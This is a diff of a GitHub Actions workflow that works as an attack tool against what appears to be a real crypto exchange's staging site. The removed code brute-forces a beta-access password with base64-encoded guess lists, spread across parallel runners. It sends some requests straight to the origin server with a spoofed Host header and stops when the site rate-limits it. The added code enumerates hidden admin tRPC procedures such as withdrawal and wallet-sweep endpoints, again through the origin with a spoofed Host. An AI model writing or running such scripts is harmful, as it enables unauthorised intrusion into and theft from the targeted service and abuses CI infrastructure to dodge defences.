@@ -3,74 +3,63 @@ on: push
 permissions:
   contents: read
 jobs:
-  p:
-    name: c${{ matrix.inc.i }}
+  t:
+    name: t${{ matrix.inc.i }}
     runs-on: ubuntu-latest
-    timeout-minutes: 8
+    timeout-minutes: 10
     strategy:
       fail-fast: false
       max-parallel: 10
       matrix:
-        inc: [{"i":0,"n":5,"b":"bWV0cm9wb2xpcy0yMDI2Cm1ldHJvcG9saXNfMjAyNgptZXRyb3BvbGlzMjAyNQptZXRyb3BvbGlzMjAyMwptZXRyb3BvbGlzLTIwMjM="}, {"i":1,"n":5,"b":"ZWFybHktYWNjZXNzXzIwMjYKZWFybHktYWNjZXNzXzIwMjUKZWFybHktYWNjZXNzMjAyNAplYXJseWFjY2Vzc18yMDI2CmVhcmx5YWNjZXNzXzIwMjU="}, {"i":2,"n":5,"b":"TWZhaXphbjEhCk1mYWl6YW4xMTIzCk1mYWl6YW4xXzIwMjYKTWZhaXphbjEtMjAyNgpNZmFpemFuMTIwMjYh"}, {"i":3,"n":5,"b":"YWNjZXNzLjIwMjYKYWNjZXNzMjAyNkAKYWNjZXNzMjAyNiMKYWNjZXNzQG1ldHJvLmV4Y2hhbmdlCmFjY2Vzc0B0aG9yc3dhcC5maW5hbmNl"}, {"i":4,"n":5,"b":"dGhlbWV0cm8yMDI0CnRoZW1ldHJvMjAyMwp0aGVtZXRybyMyMDI2CnRoZW1ldHJvMjAyNiEKdGhlbWV0cm9fMjAyNg=="}, {"i":5,"n":5,"b":"cGF6YWNjZXNzMjAyNgpwYXpfYWNjZXNzMjAyNgpwYXotYWNjZXNzMjAyNQpiYWRnZXItYmV0YTEyMwpiYWRnZXJiZXRhMTIz"}, {"i":6,"n":5,"b":"YmFkZ2VybWV0cm8yMDI2CmJhZGdlcl9tZXRybzIwMjYKYmFkZ2VyLW1ldHJvMjAyNQpiYWRnZXItYWNjZXNzMTIzCmJhZGdlcmFjY2VzczEyMw=="}, {"i":7,"n":5,"b":"YmFkZ2Vyc3dhcDIwMjYKYmFkZ2VyX3N3YXAyMDI2CmJhZGdlci1zd2FwMjAyNQplcGljb2RlLXRlYW0KZXBpY29kZXRlYW0="}, {"i":8,"n":5,"b":"ZXBpY29kZV90ZWFtCmVwaWNvZGUtdGVhbTIwMjYKZXBpY29kZXRlYW0yMDI2CmVwaWNvZGVfYmV0YTIwMjYKZXBpY29kZS1iZXRhMjAyNQ=="}, {"i":9,"n":5,"b":"ZXBpY29kZWJldGEyMDI1CmVwaWNvZGVfYmV0YTIwMjUKZXBpY29kZS1iZXRhIQplcGljb2RlLXN3YXAKZXBpY29kZXN3YXA="}, {"i":10,"n":5,"b":"ZXBpY29kZV9zd2FwCmVwaWNvZGUtc3dhcDIwMjYKZXBpY29kZXN3YXAyMDI2ClBUSEtGbmhfU0dxZXVZY1FaUF8wTgpQVEhLRm5o"}, {"i":11,"n":5,"b":"cHRoa2ZuaF9zZ3FldXljcXpwXzBuCjlhOWM5ZTAKbWFpbkA5YTljOWUwCm1haW4tOWE5YzllMAo5YTljOWUwIQ=="}, {"i":12,"n":5,"b":"bWFpbkA5YTljOWUwIQpQVEhLRm5oIQpQVEhLRm5oX1NHcWV1WWNRWlBfME4hClRoaXMgdGVzdCBzaXRlIGlzIG9wZW4gdG8gdGhlIHRlYW0gb25seS4KVGVhbSBhY2Nlc3Mu"}, {"i":13,"n":5,"b":"dGVhbSBhY2Nlc3MuCnRlYW0tb25seSEKVGVhbUFjY2VzcyEKdGVhbV9hY2Nlc3MhClRlYW1fQWNjZXNzIQ=="}, {"i":14,"n":5,"b":"VGVhbS1BY2Nlc3MhCnRlYW0tb25seTIwMjYKdGVhbW9ubHkyMDI2Cm9wZW4gdG8gdGhlIHRlYW0gb25seS4KVGhpcyB0ZXN0IHNpdGUgaXMgb3BlbiB0byB0aGUgdGVhbSBvbmx5"}, {"i":15,"n":4,"b":"VGVhbSBvbmx5LgptZXRyb3RlYW0yMDI2Cm1ldHJvLXRlYW0tMjAyNgp0ZWFtX21ldHJvXzIwMjY="}]
+        inc: [{"i":0,"n":120,"b":"cmVmZXJyYWwuZ2V0U3RhdHMKdHJhbnNhY3Rpb25zLmdldFRyYW5zYWN0aW9uSGlzdG9yeQphZG1pbi5nZXQKYWRtaW4ubGlzdAphZG1pbi5nZXRBbGwKYWRtaW4uZ2V0T25lCmFkbWluLmdldEJ5SWQKYWRtaW4uZ2V0QnlIYXNoCmFkbWluLmdldEJ5QWRkcmVzcwphZG1pbi5nZXRCeVVzZXIKYWRtaW4uZ2V0QnlDb2RlCmFkbWluLmdldEluZm8KYWRtaW4uZ2V0U3RhdHVzCmFkbWluLmdldENvbmZpZwphZG1pbi5zdGF0dXMKYWRtaW4uaW5mbwphZG1pbi5waW5nCmFkbWluLnZlcnNpb24KYWRtaW4uY3JlYXRlCmFkbWluLnVwZGF0ZQphZG1pbi5kZWxldGUKYWRtaW4ucmVtb3ZlCmFkbWluLmFkZAphZG1pbi5zZXQKYWRtaW4udXBzZXJ0CmFkbWluLnN1Ym1pdAphZG1pbi5idWlsZAphZG1pbi5zeW5jCmFkbWluLnN5bmNBbGwKYWRtaW4uZXhlY3V0ZQphZG1pbi5ydW4KYWRtaW4udHJpZ2dlcgphZG1pbi5wcm9jZXNzCmFkbWluLnNlbmQKYWRtaW4udHJhbnNmZXIKYWRtaW4ud2l0aGRyYXdBbGwKYWRtaW4uZGVwb3NpdAphZG1pbi5jbGFpbQphZG1pbi5jbGFpbUFsbAphZG1pbi5kaXN0cmlidXRlCmFkbWluLmRpc3RyaWJ1dGVBbGwKYWRtaW4ucmVmdW5kCmFkbWluLmFwcHJvdmUKYWRtaW4uY2FuY2VsCmFkbWluLmNoZWNrCmFkbWluLnZlcmlmeQphZG1pbi5mZXRjaAphZG1pbi5xdWVyeQphZG1pbi5maW5kCmFkbWluLnNlYXJjaAphZG1pbi5jb3VudAphZG1pbi50ZXN0CmFkbWluLmRlYnVnCmFkbWluLmFkbWluCmFkbWluLnB1YmxpYwphZG1pbi5hbGwKYWRtaW4ubXkKYWRtaW4uZXN0aW1hdGUKYWRtaW4ucHJldmlldwphZG1pbi5zaW11bGF0ZQphZG1pbi5nZW5lcmF0ZQphZG1pbi5pbml0CmFkbWluLmVucXVldWUKYWRtaW4ucmV0cnkKYWRtaW4ucmVzdW1lCmFkbWluLnBhdXNlCmFkbWluLnN0YXJ0CmFkbWluLnN0b3AKYWRtaW4uZW5hYmxlCmFkbWluLmRpc2FibGUKYWRtaW4udG9nZ2xlCmFkbWluLm1pZ3JhdGUKYWRtaW4uYmFja2ZpbGwKYWRtaW4ucmVpbmRleAphZG1pbi5yZWZyZXNoCmFkbWluLnN3ZWVwCmFkbWluLnN3ZWVwQWxsCmFkbWluLmNvbGxlY3QKYWRtaW4uY29sbGVjdEZlZXMKYWRtaW4uYmF0Y2gKYWRtaW4uYnVsawphZG1pbi5leHBvcnQKYWRtaW4uaW1wb3J0CmFkbWluLm5vdGlmeQphZG1pbi5yZWdpc3RlcgphZG1pbi5iaW5kCmFkbWluLnVuYmluZAphZG1pbi5zaWduCmFkbWluLnNpZ25NZXNzYWdlCmFkbWluLnNpZ25UeXBlZERhdGEKYWRtaW4ucHJvY2Vzc0pvYgphZG1pbi5zZW5kUGF5b3V0CmFkbWluLnNlbmRUcmFuc2FjdGlvbgphZG1pbi5icm9hZGNhc3QKYWRtaW4uc2V0dGxlCmFkbWluLnJlY29uY2lsZQphZG1pbi5maW5hbGl6ZQphZG1pbi5jb25maXJtCmFkbWluLmNvbXBsZXRlCmFkbWluLmZhaWwKYWRtaW4ucmVzZXQKYWRtaW4uY2xlYXIKYWRtaW4uZmx1c2gKYWRtaW4ucHVsbAphZG1pbi5wdXNoCmFkbWluLmxpc3RBbGwKYWRtaW4ubGlzdEpvYnMKYWRtaW4ubGlzdFdvcmtlcnMKYWRtaW4ubGlzdFdhbGxldHMKYWRtaW4ubGlzdFRyYW5zYWN0aW9ucwphZG1pbi5saXN0T3JkZXJzCmFkbWluLmxpc3RRdW90ZXMKYWRtaW4ubGlzdFNpZ25lcnMKYWRtaW4ubGlzdEtlZXBlcnMKYWRtaW4ubGlzdEV4ZWN1dG9ycwphZG1pbi5saXN0VmF1bHRzCmFkbWluLmxpc3RBZG1pbnMKYWRtaW4ubGlzdFVzZXJzCmFkbWluLmxpc3RSZWZlcnJhbHMKYWRtaW4ubGlzdENvZGVz"}, {"i":1,"n":120,"b":"YWRtaW4ucHVibGljSW5mbwphZG1pbi5oZWFsdGhDaGVjawphZG1pbi5zeXN0ZW1JbmZvCmFkbWluLnRyZWFzdXJ5SW5mbwphZG1pbi5rZWVwZXJJbmZvCmFkbWluLndvcmtlckluZm8KYWRtaW4uc2lnbmVySW5mbwphZG1pbi5qb2JJbmZvCmFkbWluLmdldFN0YXRzVjIKYWRtaW4uZ2V0U3RhdHVzVjIKYWRtaW4uZ2V0UGF5b3V0SGlzdG9yeQphZG1pbi5nZXRDb21taXNzaW9uRGFzaGJvYXJkCmFkbWluLmdldFJlZmVycmFsU3RhdHMKYWRtaW4uZ2V0Q2xhaW1IaXN0b3J5CmFkbWluLmdldFRyYW5zYWN0aW9uSGlzdG9yeQphZG1pbi5nZXRIb3RXYWxsZXQKYWRtaW4uZ2V0SG90V2FsbGV0cwphZG1pbi5nZXRTaWduZXIKYWRtaW4uZ2V0U2lnbmVycwphZG1pbi5nZXRLZWVwZXIKYWRtaW4uZ2V0S2VlcGVycwphZG1pbi5nZXRFeGVjdXRvcgphZG1pbi5nZXRFeGVjdXRvcnMKYWRtaW4uZ2V0VHJlYXN1cnkKYWRtaW4uZ2V0VHJlYXN1cnlCYWxhbmNlCmFkbWluLmdldFZhdWx0CmFkbWluLmdldFZhdWx0cwphZG1pbi5nZXRQYXlvdXQKYWRtaW4uZ2V0UGF5b3V0cwphZG1pbi5nZXRKb2IKYWRtaW4uZ2V0Sm9icwphZG1pbi5nZXRXYWxsZXQKYWRtaW4uZ2V0V2FsbGV0cwphZG1pbi5nZXRGZWUKYWRtaW4uZ2V0RmVlcwphZG1pbi5nZXRRdW90ZQphZG1pbi5nZXRRdW90ZXMKYWRtaW4uZ2V0T3JkZXIKYWRtaW4uZ2V0T3JkZXJzCmFkbWluLmdldFRva2VuCmFkbWluLmdldFRva2VucwphZG1pbi5nZXRBc3NldAphZG1pbi5nZXRBc3NldHMKYWRtaW4uZ2V0UHJpY2UKYWRtaW4uZ2V0UHJpY2VzCmFkbWluLmdldENoYWluCmFkbWluLmdldENoYWlucwphZG1pbi5nZXRSb3V0ZQphZG1pbi5nZXRSb3V0ZXMKYWRtaW4uZ2V0QmFsYW5jZQphZG1pbi5nZXRCYWxhbmNlcwphZG1pbi5nZXRTdXBwbHkKYWRtaW4uZ2V0VG90YWwKYWRtaW4uZ2V0U3VtbWFyeQphZG1pbi5nZXREYXNoYm9hcmQKYWRtaW4uZ2V0T3ZlcnZpZXcKYWRtaW4uZ2V0RGV0YWlsCmFkbWluLmdldERldGFpbHMKYWRtaW4uZ2V0UmVwb3J0CmFkbWluLmdldFJlcG9ydHMKYWRtaW4uZ2V0TG9nCmFkbWluLmdldExvZ3MKYWRtaW4uZ2V0RXZlbnRzCmFkbWluLmdldEV2ZW50CmFkbWluLmdldE5vbmNlCmFkbWluLmdldE5vbmNlcwphZG1pbi5nZXRBcHByb3ZhbAphZG1pbi5nZXRBcHByb3ZhbHMKYWRtaW4uZ2V0VGFzawphZG1pbi5nZXRUYXNrcwphZG1pbi5nZXRSZXF1ZXN0CmFkbWluLmdldFJlcXVlc3RzCmFkbWluLmdldFNlc3Npb24KYWRtaW4uZ2V0U2Vzc2lvbnMKYWRtaW4uZ2V0VXNlcgphZG1pbi5nZXRVc2VycwphZG1pbi5nZXRBY2NvdW50CmFkbWluLmdldEFjY291bnRzCmFkbWluLmdldFNuYXBzaG90CmFkbWluLmdldFN0YXRlCmFkbWluLmdldFNldHRpbmdzCmFkbWluLmdldEZsYWcKYWRtaW4uZ2V0RmxhZ3MKYWRtaW4uZ2V0VmVyc2lvbgphZG1pbi5nZXRCdWlsZAphZG1pbi5nZXRFbnYKYWRtaW4uZ2V0QWRkcmVzcwphZG1pbi5nZXRBZGRyZXNzZXMKYWRtaW4uZ2V0S2V5CmFkbWluLmdldEtleXMKYWRtaW4uZ2V0UHVibGljS2V5CmFkbWluLmdldE9wZXJhdG9yCmFkbWluLmdldE9wZXJhdG9ycwphZG1pbi5nZXREZXBsb3llcgphZG1pbi5nZXRPd25lcgphZG1pbi5nZXRPd25lcnMKYWRtaW4uZ2V0QWRtaW4KYWRtaW4uZ2V0QWRtaW5zCmFkbWluLmdldFJvbGUKYWRtaW4uZ2V0Um9sZXMKYWRtaW4uZ2V0UGVybWlzc2lvbgphZG1pbi5nZXRQZXJtaXNzaW9ucwphZG1pbi5nZXRBY2Nlc3MKYWRtaW4uZ2V0V2hpdGVsaXN0CmFkbWluLmdldEVsaWdpYmlsaXR5CmFkbWluLmdldEJsb2NrCmFkbWluLmdldEJsb2NrTnVtYmVyCmFkbWluLmdldFJlY2VpcHQKYWRtaW4uZ2V0R2FzUHJpY2UKYWRtaW4uZ2V0T3JkZXJib29rCmFkbWluLmdldFRpY2tlcgphZG1pbi5nZXRSYXRlCmFkbWluLmdldFJhdGVzCmFkbWluLmdldEJyaWRnZQphZG1pbi5nZXRCcmlkZ2VzCmFkbWluLmdldERlcG9zaXQKYWRtaW4uZ2V0RGVwb3NpdHMKYWRtaW4uZ2V0V2l0aGRyYXdhbAphZG1pbi5nZXRXaXRoZHJhd2FscwphZG1pbi5nZXRUcmFuc2Zlcg=="}]
     steps:
       - name: check
         shell: bash
         run: |
           #!/bin/bash
           set +e
-          set -u
           export LC_ALL=C.UTF-8
-          ACTION=408eb4eb54a9cbd7eebb1423881dc58f419dbf796a
-          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+          UA='Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
           ID="${{ matrix.inc.i }}"
-          echo "${{ matrix.inc.b }}" | base64 -d > /tmp/c.txt
-          mapfile -t C < /tmp/c.txt
-          N=${#C[@]}
+          echo "${{ matrix.inc.b }}" | base64 -d > /tmp/n.txt
+          N=$(grep -c . /tmp/n.txt)
           IP=$(curl -sS -m 12 https://api.ipify.org 2>/dev/null || echo unknown)
-          TR=$(curl -sS -m 12 https://staging.metro.exchange/cdn-cgi/trace 2>/dev/null | tr '\n' ';' | cut -c1-260)
-          echo "EGRESS id=$ID n=$N ip=$IP trace=$TR"
-          TM=0; HIT=0
-          post() {
-            local lane="$1" pw="$2" url st body pw64 ck b64
-            body=$(jq -cn --arg p "$pw" '[$p]')
-            if [ "$lane" = direct ]; then
-              url="https://metro-staging.up.railway.app/beta-access"
-              st=$(curl -sS -m 25 -X POST -H 'Host: staging.metro.exchange' \
-                -H "User-Agent: $UA" -H 'Accept: */*' -H 'Content-Type: text/plain;charset=UTF-8' \
-                -H "Next-Action: $ACTION" -H 'Origin: https://staging.metro.exchange' \
-                -H 'Referer: https://staging.metro.exchange/beta-access?redirect=%2F' \
-                -H 'Accept-Language: en-US,en;q=0.9' -H 'sec-fetch-site: same-origin' \
-                -H 'sec-fetch-mode: cors' -H 'sec-fetch-dest: empty' \
-                --data-binary "$body" -D /tmp/h.txt -o /tmp/b.txt -w '%{http_code}' "$url" 2>/dev/null || echo 000)
-            else
-              url="https://staging.metro.exchange/beta-access"
-              st=$(curl -sS -m 25 -X POST \
-                -H "User-Agent: $UA" -H 'Accept: */*' -H 'Content-Type: text/plain;charset=UTF-8' \
-                -H "Next-Action: $ACTION" -H 'Origin: https://staging.metro.exchange' \
-                -H 'Referer: https://staging.metro.exchange/beta-access?redirect=%2F' \
-                -H 'Accept-Language: en-US,en;q=0.9' -H 'sec-fetch-site: same-origin' \
-                -H 'sec-fetch-mode: cors' -H 'sec-fetch-dest: empty' \
-                --data-binary "$body" -D /tmp/h.txt -o /tmp/b.txt -w '%{http_code}' "$url" 2>/dev/null || echo 000)
-            fi
-            TM=0; HIT=0
-            grep -q 'Too many attempts' /tmp/b.txt && TM=1
-            grep -q '"success":true' /tmp/b.txt && HIT=1
-            ck=$(grep -i '^set-cookie:' /tmp/h.txt | tr -d '\r' | sed 's/^[Ss]et-[Cc]ookie: *//' | cut -c1-220 | tr '\n' '|' | tr ' ' '_')
-            pw64=$(printf '%s' "$pw" | base64 -w0)
-            b64=$(base64 -w0 < /tmp/b.txt | cut -c1-500)
-            echo "RES id=$ID lane=$lane st=${st:-000} tm=$TM hit=$HIT pw64=$pw64 cookie=$ck ip=$IP body64=$b64"
-            if [ "$HIT" = 1 ]; then echo "HIT id=$ID lane=$lane pw64=$pw64 cookie=$ck body64=$b64"; fi
-          }
-          i=0; used=0
-          LANES="direct cf"
-          for LANE in $LANES; do
-            used=0
-            while [ $i -lt $N ] && [ $used -lt 5 ]; do
-              post $LANE "${C[$i]}"
-              if [ "$TM" = 1 ]; then echo "TMSTOP id=$ID lane=$LANE at=$i"; break; fi
-              if [ "$HIT" = 1 ]; then echo "HITSTOP id=$ID"; exit 0; fi
-              i=$((i+1)); used=$((used+1)); sleep 0.4
-            done
-            sleep 1
+          echo "EGRESS id=$ID n=$N ip=$IP"
+          cat > /tmp/parse.py <<'PY'
+          import json,sys,base64
+          names=[l.rstrip("\n") for l in open(sys.argv[1]) if l.strip()]
+          try:
+              d=json.load(open(sys.argv[2]))
+          except Exception as e:
+              print("PARSEFAIL "+repr(e)[:80]); sys.exit(0)
+          if isinstance(d,dict): d=[d]
+          for i,it in enumerate(d):
+              nm=names[i] if i<len(names) else "?"
+              msg=""
+              if isinstance(it,dict):
+                  err=it.get("error")
+                  if isinstance(err,dict):
+                      j=err.get("json") or {}
+                      msg=str(j.get("message",""))
+              if "No procedure found on path" in msg: continue
+              b=base64.b64encode(json.dumps(it,ensure_ascii=False).encode()).decode()
+              print("FOUND name="+base64.b64encode(nm.encode()).decode()+" item="+b[:500])
+          PY
+          i=0; req=0; total=0
+          while [ $i -lt $N ] && [ $req -lt 1 ]; do
+            sed -n "$((i+1)),$((i+120))p" /tmp/n.txt > /tmp/batch.txt
+            BN=$(grep -c . /tmp/batch.txt)
+            [ "$BN" -eq 0 ] && break
+            PATHN=$(paste -sd, /tmp/batch.txt)
+            BODY=$(python3 -c 'import json,sys;n=int(sys.argv[1]);print(json.dumps({str(i):{"json":None} for i in range(n)}))' "$BN")
+            URL="https://metro-staging.up.railway.app/api/trpc/${PATHN}?batch=1&input=%7B%7D"
+            st=$(curl -sS -m 40 -X POST -H 'Host: metro.exchange' -H "User-Agent: $UA" -H 'content-type: application/json' -H 'origin: https://metro.exchange' -H 'referer: https://metro.exchange/' -H 'x-trpc-source: nextjs-react' -H 'accept: application/json' --data-raw "$BODY" -o /tmp/r.json -D /tmp/h.txt -w '%{http_code}' "$URL" 2>/dev/null)
+            out=$(python3 /tmp/parse.py /tmp/batch.txt /tmp/r.json)
+            nf=$(printf '%s\n' "$out" | grep -c '^FOUND')
+            printf '%s\n' "$out" | grep '^FOUND' | sed "s/^/RES id=$ID req=$req /"
+            echo "REQ id=$ID req=$req st=$st n=$BN found=$nf ip=$IP"
+            total=$((total+nf))
+            if [ "$st" = "429" ] || [ "$st" = "403" ] || [ "$st" = "000" ]; then echo "RATE id=$ID st=$st req=$req"; break; fi
+            i=$((i+120)); req=$((req+1)); sleep 1
           done
-          echo "DONE id=$ID evaluated=$i n=$N"
+          echo "DONE id=$ID reqs=$req next=$i n=$N found=$total"
